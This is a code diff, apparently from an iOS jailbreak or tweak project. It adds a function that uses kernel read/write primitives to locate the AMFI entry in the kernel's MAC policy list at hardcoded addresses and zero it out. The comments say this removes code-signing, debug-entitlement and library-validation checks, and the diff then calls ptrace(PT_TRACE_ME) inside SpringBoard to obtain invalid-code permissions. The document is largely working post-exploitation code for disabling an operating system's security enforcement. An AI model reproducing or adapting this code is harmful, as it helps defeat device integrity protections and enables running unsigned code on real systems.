@@ -296,15 +296,83 @@ BOOL TCExecProbeSelfTest(NSString **summary, NSError **error) {
     return YES;
 }
 
-/* Disposable get-task-allow child of the watcher process. SpringBoard can
- * PT_ATTACHEXC it; the attach path then runs cs_allow_invalid() on the tracer
- * (SpringBoard) too. The child only calls pause(), which is safe after fork. */
-static pid_t EPDummyTracee(void) {
-    pid_t pid = fork();
-    if (pid == 0) {
-        for (;;) pause();
+/* mac_policy_list in the 24A446 kernelcache (__DATA_CONST, read-only late):
+ *   +0x00 numloaded, +0x04 max, +0x08 maxindex, +0x0c staticmax,
+ *   +0x10 chunks, +0x14 freehint, +0x18 entries (mac_policy_conf **).
+ * If more than the 8 static policies are loaded, entries points to a kalloc'd
+ * array. Clearing the AMFI slot makes MAC_POLICY_ITERATE skip AMFI entirely
+ * (mpc == NULL -> continue), so its proc_check_debug / proc_check_run_cs_invalid
+ * / mmap (library validation) hooks disappear. */
+static void EPNullAmfiPolicy(TCKernel *kernel) {
+    const uint64_t listStatic = 0xfffffe0007e9b0c0ULL;
+    const uint64_t dataConstStart = 0xfffffe0007d80000ULL;
+    const uint64_t dataConstEnd = 0xfffffe0007ec0000ULL;
+    uint64_t slide = kernel.kernelSlide;
+    uint64_t list = listStatic + slide;
+    uint32_t hdr[6] = {0};
+    uint64_t entriesRaw = 0;
+    if (!EPRead(kernel, list, hdr, sizeof(hdr)) ||
+        !EPRead(kernel, list + 0x18, &entriesRaw, sizeof(entriesRaw))) {
+        TCTweakCoreWatcherLog(@"EPMAC read mac_policy_list failed");
+        return;
     }
-    return pid;
+    uint64_t entries = EPNormalizePointer(entriesRaw);
+    TCTweakCoreWatcherLog([NSString stringWithFormat:
+        @"EPMAC list=0x%llx numloaded=%u max=%u maxindex=%u staticmax=%u chunks=%u freehint=%u entries=0x%llx",
+        (unsigned long long)list, hdr[0], hdr[1], hdr[2], hdr[3], hdr[4], hdr[5],
+        (unsigned long long)entries]);
+    if (!EPIsKernelPointer(entries) || hdr[0] > 64 || hdr[2] > 64) {
+        TCTweakCoreWatcherLog(@"EPMAC implausible mac_policy_list; not touching");
+        return;
+    }
+    BOOL entriesRO = (entries >= dataConstStart + slide &&
+                      entries < dataConstEnd + slide);
+    TCTweakCoreWatcherLog([NSString stringWithFormat:
+        @"EPMAC entries=0x%llx %@", (unsigned long long)entries,
+        entriesRO ? @"in-__DATA_CONST(RO)" : @"heap(writable?)"]);
+    int amfiIndex = -1;
+    for (uint32_t i = 0; i <= hdr[2] && i < 64; ++i) {
+        uint64_t mpcRaw = 0;
+        if (!EPRead(kernel, entries + (uint64_t)i * 8, &mpcRaw, sizeof(mpcRaw)) ||
+            !mpcRaw) {
+            continue;
+        }
+        uint64_t mpc = EPNormalizePointer(mpcRaw);
+        if (!EPIsKernelPointer(mpc)) continue;
+        uint64_t namePtrRaw = 0;
+        char name[48] = {0};
+        if (EPRead(kernel, mpc, &namePtrRaw, sizeof(namePtrRaw))) {
+            uint64_t namePtr = EPNormalizePointer(namePtrRaw);
+            if (EPIsKernelPointer(namePtr)) {
+                (void)EPRead(kernel, namePtr, name, sizeof(name) - 1);
+            }
+        }
+        name[sizeof(name) - 1] = '\0';
+        TCTweakCoreWatcherLog([NSString stringWithFormat:
+            @"EPMAC [%u] mpc=0x%llx name=%s", i,
+            (unsigned long long)mpc, name[0] ? name : "?"]);
+        if (strstr(name, "AppleMobileFileIntegrity") ||
+            strstr(name, "AMFI")) {
+            amfiIndex = (int)i;
+        }
+    }
+    if (amfiIndex < 0) {
+        TCTweakCoreWatcherLog(@"EPMAC AMFI policy not found");
+        return;
+    }
+    if (entriesRO) {
+        TCTweakCoreWatcherLog([NSString stringWithFormat:
+            @"EPMAC AMFI at [%d] but entries array is read-only; skip", amfiIndex]);
+        return;
+    }
+    uint64_t slot = entries + (uint64_t)amfiIndex * 8;
+    BOOL zeroed = [kernel zero64:slot];
+    uint64_t verify = 1;
+    BOOL readOK = EPRead(kernel, slot, &verify, sizeof(verify));
+    TCTweakCoreWatcherLog([NSString stringWithFormat:
+        @"EPMAC AMFI slot=0x%llx zero64=%d verify_ok=%d verify=0x%llx",
+        (unsigned long long)slot, zeroed, readOK,
+        (unsigned long long)verify]);
 }
 
 BOOL TCExecProbeRemote(uint64_t targetProcAddress, NSString **summary,
@@ -377,31 +445,21 @@ BOOL TCExecProbeRemote(uint64_t targetProcAddress, NSString **summary,
             (unsigned)(txmWord & 1ULL)]);
     }
 
-    /* Walk SpringBoard through the path a debugger uses. PT_TRACE_ME failed
-     * (-1): its parent launchd is not allowed to trace it. Instead fork a
-     * disposable get-task-allow child of ours and have SpringBoard
-     * PT_ATTACHEXC it. The attach path calls cs_allow_invalid() on both the
-     * tracee and the tracer (SpringBoard): cs_allow_invalid ->
-     * csm_allow_invalid_code(pmap) -> TXM AllowInvalidCode. If TXM grants it,
-     * vm_map_protect(RX) can register the page as a debug region by itself. */
-    pid_t traceePid = EPDummyTracee();
-    int traceeErrno = errno;
-    if (traceePid > 0) {
-        /* PT_ATTACHEXC = 14 (plain PT_ATTACH is ENOTSUP on iOS). */
-        uint64_t ptraceArgs[8] = {14, (uint64_t)traceePid, 0, 0,
-            0, 0, 0, 0};
-        uint64_t ptraceRet = ~0ULL;
-        NSError *ptraceError = nil;
-        BOOL ptraceOK = krw_duo_general_call_name("ptrace", ptraceArgs,
-                                                  &ptraceRet, &ptraceError);
-        TCTweakCoreWatcherLog([NSString stringWithFormat:
-            @"TCVMPROBE REMOTE ptrace(PT_ATTACHEXC, child=%d) ok=%d ret=0x%llx err=%@",
-            traceePid, ptraceOK, (unsigned long long)ptraceRet,
-            ptraceError.localizedDescription ?: @"none"]);
-    } else {
-        TCTweakCoreWatcherLog([NSString stringWithFormat:
-            @"TCVMPROBE REMOTE fork failed errno=%d", traceeErrno]);
-    }
+    /* Strip AMFI from the MAC policy list first so the entitlement gates
+     * (proc_check_debug / proc_check_run_cs_invalid / library validation)
+     * stop running. Then PT_TRACE_ME inside SpringBoard reaches
+     * cs_allow_invalid() -> csm_allow_invalid_code() -> TXM. */
+    EPNullAmfiPolicy(kernel);
+
+    uint64_t ptraceArgs[8] = {0 /* PT_TRACE_ME */, 0, 0, 0, 0, 0, 0, 0};
+    uint64_t ptraceRet = ~0ULL;
+    NSError *ptraceError = nil;
+    BOOL ptraceOK = krw_duo_general_call_name("ptrace", ptraceArgs,
+                                              &ptraceRet, &ptraceError);
+    TCTweakCoreWatcherLog([NSString stringWithFormat:
+        @"TCVMPROBE REMOTE ptrace(PT_TRACE_ME) ok=%d ret=0x%llx err=%@",
+        ptraceOK, (unsigned long long)ptraceRet,
+        ptraceError.localizedDescription ?: @"none"]);
 
     /* Fault the page in as a plain anonymous RW page first. */
     callError = nil;
